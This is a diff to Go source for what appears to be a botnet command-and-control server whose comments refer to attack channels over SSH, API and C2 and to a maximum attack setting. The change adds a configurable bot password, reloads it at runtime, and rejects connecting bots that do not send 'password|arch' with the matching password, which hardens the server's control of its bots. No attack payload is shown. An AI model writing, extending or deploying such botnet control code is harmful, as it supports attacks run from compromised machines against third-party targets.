@@ -30,6 +30,7 @@ type Config struct {
 	Logging             bool    `json:"logging"`
 	TemplateAnim        bool    `json:"template_anim"`
 	TemplateAnimSpeed   float64 `json:"template_anim_speed"`
+	BotPassword         string  `json:"bot_password"`
 }
 
 type User struct {
@@ -163,6 +164,7 @@ var usersFilePath string
 // ssh_port and tcp_port are excluded — changing ports requires reopening listeners.
 var configMu sync.RWMutex
 var runtimeMaxAttack int
+var runtimeBotPassword string
 
 // attacksDisabled, tum saldiri kanallarini (SSH + API + C2) kapatmak icin kullanilir.
 // true ise hicbir kullanici/API saldiri gonderemez; false ise normal calisma.
@@ -351,6 +353,7 @@ func main() {
 	// Runtime config alanlarini global degiskenlere aktar
 	configMu.Lock()
 	runtimeMaxAttack = config.MaxAttack
+	runtimeBotPassword = config.BotPassword
 	runtimeAPIPort = config.APIPort
 	runtimeTitleTemplate = config.TitleTemplate
 	runtimeTitleUpdateInterval = config.TitleUpdateInterval
@@ -1217,6 +1220,7 @@ func reloadAllConfigs(promptTemplatePath, planTemplatePath string) (newPrompt, n
 	}
 	configMu.Lock()
 	runtimeMaxAttack = cfg.MaxAttack
+	runtimeBotPassword = cfg.BotPassword
 	runtimeTitleTemplate = cfg.TitleTemplate
 	runtimeTitleUpdateInterval = cfg.TitleUpdateInterval
 	runtimeCaptcha = cfg.Captcha
@@ -3039,11 +3043,20 @@ func handleBotConnection(conn net.Conn) {
 	}
 	conn.SetReadDeadline(time.Time{})
 
-	arch := "other"
-	msg := strings.TrimSpace(firstLine)
+	// Bot authentication: Password|Arch
+	parts := strings.Split(strings.TrimSpace(firstLine), "|")
+	if len(parts) < 2 {
+		return
+	}
+	clientPassword := parts[0]
+	arch := parts[1]
 
-	if strings.HasPrefix(msg, "INFO|") {
-		arch = strings.TrimPrefix(msg, "INFO|")
+	configMu.RLock()
+	expectedPassword := runtimeBotPassword
+	configMu.RUnlock()
+
+	if clientPassword != expectedPassword {
+		return
 	}
 
 	bot := &BotInfo{
